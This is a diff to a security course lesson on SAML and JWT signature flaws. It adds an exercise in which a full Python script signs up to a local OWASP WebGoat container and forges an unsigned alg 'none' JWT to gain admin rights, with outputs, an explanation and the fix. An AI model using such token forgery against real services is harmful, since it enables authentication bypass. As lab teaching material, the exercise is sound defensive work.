@@ -7,7 +7,7 @@ concepts:
   - SAML signatures the service provider misreads
   - Algorithm confusion
   - Untrusted key headers, kid and jku
-minutes: 140
+minutes: 165
 status: reviewed
 verified: 2026-12-03
 ---
@@ -49,13 +49,14 @@ OpenSSL 3.0.13 30 Jan 2024 (Library: OpenSSL 3.0.13 30 Jan 2024)
 ```
 
 - For the firewall example only: ModSecurity and the Core Rule Set from Lesson 21.9. Without them, skip that one block.
+- For Try it Part 4 only: Podman, which [Single sign-on and federation](lesson:sso) installs in its Try it Part 7 (the PC & lab setup page "Podman" has the one sudo line), an internet connection for one download, and about 600 MB of free disk space. Podman and OWASP WebGoat are free. Part 4's outputs were captured on December 13, 2026 in WSL2 Ubuntu 24.04.5 with Podman 4.9.3, Python 3.12.3 and WebGoat 2026.5. If you can't run containers, do Part 4 from the outputs shown and in Check your answers.
 
 The course ran every block on December 3, 2026 in WSL2 Ubuntu 24.04 with Python 3.12.3 and the versions above; signxml 5.4.0 was released that same day. Keys, IDs and times differ on every run. The users and keys are made up. Every service listens on `127.0.0.1` only and stops at the end of its block, and names ending in `.localhost` reach that address, as in [OAuth flaws and subdomain takeover](lesson:oauth-flaws-and-subdomain-takeover).
 
 ## What you'll be able to do
 
 - Get past a SAML service provider that treats the signature as optional, reads outside the signed assertion, or reads only part of the signed text, and fix it.
-- Forge a JWT through algorithm confusion, and show why pinning the algorithm stops it.
+- Forge a JWT through algorithm confusion and, in OWASP WebGoat, with `alg` `none`, and show why pinning the algorithm stops both.
 - Abuse a `kid` that reaches a database query and a `jku` the service follows, and fix both with a key set known in advance.
 - Say what each service's log and the firewall show of each attack.
 
@@ -687,7 +688,7 @@ Every request passed, and no attack rule matched any of them: the three forged r
 
 ## Try it
 
-This exercise takes about 25 minutes. Stand in `~/m21lab/signed` for every part. Part 1 needs the token files the second and third sections made (`ls mallory.jwt confusion.jwt kid.jwt jku.jwt` must list all four), Part 2 needs `api-found.log` and Part 3 needs `saml-found.log`, the copies those sections saved; if any is missing, rerun the section's blocks in order. Nothing here needs sudo or the network.
+This exercise takes about 50 minutes. Stand in `~/m21lab/signed` for every part. Part 1 needs the token files the second and third sections made (`ls mallory.jwt confusion.jwt kid.jwt jku.jwt` must list all four), Part 2 needs `api-found.log` and Part 3 needs `saml-found.log`, the copies those sections saved; if any is missing, rerun the section's blocks in order. Parts 1 to 3 need no sudo or network. Part 4 runs OWASP WebGoat in a Podman container on `127.0.0.1` and downloads its image once.
 
 **Part 1: Read the headers**
 
@@ -757,9 +758,98 @@ python3 -c "import json; [print(e['assertions'], e['signed'], e.get('user'), e['
 
 Expected: two lines, the stripped and the wrapped responses. The comment response isn't listed. Why not, and what other record would show that dana never signed in?
 
+**Part 4: Signature exclusion in a real Java app, OWASP WebGoat**
+
+Purpose: the SAML section's first mistake was a check that ran only when a signature was there. Here you meet the same mistake in a JWT, in OWASP WebGoat, a free, open-source and deliberately insecure Java application that OWASP keeps for teaching. Its JWT lesson has a voting page that gives each visitor a token signed with HMAC-SHA512 (`HS512`) and lets only an admin reset the votes.
+
+Do: this is the one part of the lesson that downloads anything. Start WebGoat 2026.5 in a Podman container that listens only on your own machine (`127.0.0.1`); Podman is the container engine [Single sign-on and federation](lesson:sso) installed in its Try it Part 7. Only port 8080 is published, because this part doesn't need WebWolf, WebGoat's helper on port 9090. The first `podman run` downloads the image once (about 580 MB). `wgnone.py` signs up a WebGoat user, `northstar1`, opens the JWT lesson, and takes the token the voting page gives to Tom. Then it asks for a reset three times: with Tom's token as issued; with `admin` changed to `true` and the original signature kept; and with `admin` `true`, the header changed to `{"alg":"none"}` and no signature at all. Last, it reads WebGoat's overview of the JWT lesson. The password `labpass1` is a lab value for an app nobody else can reach (WebGoat wants 6 to 10 characters); never reuse it. WebGoat is built to be attacked, so never publish its ports on any address but `127.0.0.1`.
+
+**Linux**
+
+```bash
+# Work in the lab folder
+mkdir -p ~/m21lab/signed && cd ~/m21lab/signed
+# Start WebGoat 2026.5, published only on 127.0.0.1 port 8080 (> /dev/null hides the new container's ID)
+podman run -d --name webgoat -p 127.0.0.1:8080:8080 docker.io/webgoat/webgoat:v2026.5 > /dev/null
+# Wait until WebGoat's sign-in page answers, then print ready
+until curl --noproxy '*' -sf -o /dev/null http://127.0.0.1:8080/WebGoat/login; do sleep 2; done; echo ready
+# Write wgnone.py: signs up to WebGoat, takes Tom's voting token, and sends three versions of it
+cat > wgnone.py <<'PY'
+# wgnone.py: sign up to the lab WebGoat, take Tom's token from its voting page, and try three versions of it
+import base64, http.cookiejar, json, urllib.parse, urllib.request
+W = 'http://127.0.0.1:8080/WebGoat'
+jar = http.cookiejar.CookieJar()
+web = urllib.request.build_opener(urllib.request.ProxyHandler({}), urllib.request.HTTPCookieProcessor(jar))
+
+def enc(part):
+    return base64.urlsafe_b64encode(json.dumps(part, separators=(',', ':')).encode()).rstrip(b'=').decode()
+
+def dec(text):
+    return json.loads(base64.urlsafe_b64decode(text + '=' * (-len(text) % 4)))
+
+def reset(token):
+    """Ask the voting page to reset all votes with this token as the access_token cookie."""
+    session = next(c.value for c in jar if c.name == 'JSESSIONID')
+    req = urllib.request.Request(W + '/JWT/votings', data=b'', method='POST',
+                                 headers={'Cookie': f'JSESSIONID={session}; access_token={token}'})
+    with urllib.request.build_opener(urllib.request.ProxyHandler({})).open(req, timeout=10) as r:
+        a = json.load(r)
+    return a['feedback'] + (' | ' + a['output'][:58] if a['output'] else '')
+
+form = {'username': 'northstar1', 'password': 'labpass1', 'matchingPassword': 'labpass1', 'agree': 'agree'}
+web.open(W + '/register.mvc', urllib.parse.urlencode(form).encode(), timeout=10)  # sign up, which signs in
+web.open(W + '/JWT.lesson', timeout=10)                                       # open the JWT lesson
+web.open(W + '/JWT/votings/login?user=Tom', timeout=10)                       # WebGoat issues Tom's token
+tom = next(c.value for c in jar if c.name == 'access_token')
+header, claims, signature = tom.split('.')
+print("a. Tom's token      :", dec(header), dec(claims), f'signature {len(signature)} characters')
+print('b. as issued        :', reset(tom))
+admin = dict(dec(claims), admin='true')
+print('c. admin, HS512 sig :', reset(f'{header}.{enc(admin)}.{signature}'))
+print('d. admin, alg none  :', reset(f"{enc({'alg': 'none'})}.{enc(admin)}."))
+with web.open(W + '/service/lessonoverview.mvc/JWT', timeout=10) as r:
+    done = [a['assignment']['name'] for a in json.load(r) if a['solved']]
+print('e. lesson overview  :', 'solved', done)
+PY
+# Run wgnone.py
+python3 wgnone.py
+```
+
+```text
+ready
+a. Tom's token      : {'alg': 'HS512'} {'iat': 1797990925, 'admin': 'false', 'user': 'Tom'} signature 86 characters
+b. as issued        : Only an admin user can reset the votes
+c. admin, HS512 sig : Not a valid JWT token, please try again | io.jsonwebtoken.SignatureException: JWT signature does not
+d. admin, alg none  : Congratulations. You have successfully completed the assignment.
+e. lesson overview  : solved ['JWTVotesEndpoint']
+```
+
+Now count what WebGoat logged about it, check what is listening, and remove the container.
+
+**Linux**
+
+```bash
+# Count the lines in WebGoat's own log about the voting page, its token or the signature failure
+podman logs webgoat 2>&1 | grep -c -i -E 'votings|access_token|SignatureException'
+# Show what listens on port 8080
+ss -ltn | grep 8080
+# Stop and remove the WebGoat container (the image stays for next time)
+podman stop webgoat > /dev/null && podman rm webgoat
+```
+
+```text
+0
+LISTEN 0      4096        127.0.0.1:8080      0.0.0.0:*
+webgoat
+```
+
+Expected: `ready`, then Tom's token with header `{'alg': 'HS512'}`, `admin` `'false'` and an 86-character signature. Its `iat` differs on every run and lies 10 days ahead of the time you ran it. Line b should be refused as not admin, line c refused with jjwt's `SignatureException`, line d accepted with `Congratulations`, and line e should list `JWTVotesEndpoint` as solved. The log count should be `0`, and `ss` should show WebGoat only on `127.0.0.1`. Before you read the answer, work out why line c fails and line d doesn't, when line d's token carries even less proof than line c's.
+
+If it differs: If `podman` says `command not found`, install Podman as the PC & lab setup page "Podman" shows, then start again. If `podman run` says `address already in use`, another program has port 8080, perhaps the Keycloak container from Lesson 10.5: `ss -ltnp | grep 8080` names it, and `podman rm -f kc` removes that one. If the name `webgoat` is already in use, or `wgnone.py` stops with `StopIteration` because `northstar1` already exists from an earlier try, run `podman rm -f webgoat` and start again from `podman run`. If `ready` never comes, `podman logs webgoat | tail` shows why.
+
 ## Summary
 
-- A signature proves that the element it references is unchanged, nothing more. A service provider must require it, verify it against the identity provider's pinned certificate, and expect exactly one reference.
+- A signature proves that the element it references is unchanged, nothing more. A service provider must require it, verify it against the identity provider's pinned certificate, and expect exactly one reference. The same goes for JWTs: OWASP WebGoat's voting page checks a signature only when the token has one, so an unsigned `alg` `none` token with `admin` `true` gets in.
 - XML signature wrapping keeps the signed assertion and adds one the service reads instead. Work only on the data the verifier returns.
 - Comments aren't covered by signxml's default canonical form, so one can split a signed value; reading only the text before it changes the name. Read all the text of the signed element.
 - Algorithm confusion makes a verifier treat an RSA public key as an HMAC secret. The caller chooses the algorithm, and each key has one algorithm.
@@ -791,6 +881,8 @@ Expected: two lines, the stripped and the wrapped responses. The comment respons
 2. The real run printed two lines: the `HS256` token with the SQL `kid`, and the `RS256` token with `kid` `mallory-1` and the `jku` URL, both `allowed`. (The confusion token was in an earlier run of this log, which the third section's block started fresh.) **The header check works even where verification is broken, so put it in front of verification as well as in the log review.**
 3. The real run printed two lines: the stripped response, with an assertion and no signature, and the wrapped one, with two assertions and one reference. **The comment response was structurally perfect: one assertion, signed, referenced.** Only a record outside the wiki shows the truth: the identity provider's own log has no sign-in by dana at that time, only by her look-alike account.
 
+4. The real run printed Tom's `HS512` token with `admin` `'false'`, then `Only an admin user can reset the votes`, then `Not a valid JWT token` with jjwt's `SignatureException`, then `Congratulations` for the unsigned token, with `JWTVotesEndpoint` solved, and 0 lines in WebGoat's log. **WebGoat verifies the signature only when there is one.** Its source for 2026.5 reads the cookie with jjwt 0.9.1's `Jwts.parser().setSigningKey(...).parse(token)`. jjwt documents `parse` as returning a JWT or a JWS, and throwing `SignatureException` only if a JWS signature was found but couldn't be verified. Line c's token has a signature, so the HMAC is checked and the changed claim is caught. Line d's token has `alg` `none` and no signature, so nothing is checked and `admin` `true` is believed: signature exclusion, the SAML section's first mistake, in a JWT. The fix is to call the method that requires a signed token, `parseClaimsJws`, which jjwt documents as throwing `UnsupportedJwtException` for anything that isn't a signed claims JWT, and to accept only `HS512`, as PyJWT's `algorithms` list does. Part 1's header check would refuse it on sight too: `alg` `none` from a service that only issues `HS512`. WebGoat logged none of the three attempts, so the evidence would have to come from a gateway in front of it or from the votes being reset.
+
 ## Sources and further reading
 
 Sources and facts checked as of December 3, 2026.
@@ -801,4 +893,7 @@ Sources and facts checked as of December 3, 2026.
 - signxml, [documentation](https://xml-security.github.io/signxml/) and [PyPI page](https://pypi.org/project/signxml/) (5.4.0, December 3, 2026): trust only the data `verify()` returns; wrapping and comment-induced truncation as examples; pin trust with `x509_cert`; `expect_references`; C14N 1.1 as the default.
 - PyJWT, [usage guide](https://pyjwt.readthedocs.io/en/stable/usage.html) and [PyPI page](https://pypi.org/project/PyJWT/) (2.15.1): `algorithms`, `audience`, `issuer`, required claims, `get_unverified_header`.
 - IETF, [RFC 8725: JSON Web Token Best Current Practices](https://www.rfc-editor.org/rfc/rfc8725.html) (February 2020): algorithm verification and one key per algorithm (3.1), `kid` injection and `jku` or `x5u` server-side request forgery (3.10). [RFC 7515: JSON Web Signature](https://www.rfc-editor.org/rfc/rfc7515.html): `alg`, `jku`, `jwk`, `kid` and `x5u` (4.1).
+- OWASP WebGoat, [README](https://github.com/WebGoat/WebGoat) (release v2026.5): the `webgoat/webgoat` image, `docker run` with `127.0.0.1:8080` and `127.0.0.1:9090` for WebGoat and WebWolf, the warning that a running WebGoat leaves the machine extremely vulnerable, and the GPL-2.0-or-later license in its `LICENSE.txt`. Its source at v2026.5: [`JWTVotesEndpoint.java`](https://github.com/WebGoat/WebGoat/blob/v2026.5/src/main/java/org/owasp/webgoat/lessons/jwt/JWTVotesEndpoint.java) (the `HS512` token, `iat` set 10 days ahead, the admin check and `parse`), `pom.xml` (jjwt 0.9.1) and `UserForm.java` (passwords of 6 to 10 characters).
+- jjwt 0.9.1, [`JwtParser.java`](https://github.com/jwtk/jjwt/blob/0.9.1/src/main/java/io/jsonwebtoken/JwtParser.java): `parse` returns a JWT or a JWS and throws `SignatureException` only when a JWS signature is found and fails; `parseClaimsJws` throws `UnsupportedJwtException` for anything but a signed claims JWT.
+- Part 4 run on the author's PC on December 13, 2026 (WSL2 Ubuntu 24.04.5, Podman 4.9.3, WebGoat 2026.5), twice, with the same output apart from `iat`.
 - WSL2 Ubuntu 24.04 runs on December 3, 2026 with lxml 6.2.1, signxml 5.4.0, PyJWT 2.15.1, cryptography 50.0.2 and OpenSSL 3.0.13: every verification, refusal and log line shown, including lxml's `.text` stopping at the comment. Files of the Ubuntu 24.04 packages `modsecurity-crs` 3.3.5-2 and `libapache2-mod-security2` 2.9.7-1build3: the firewall configuration and rules.
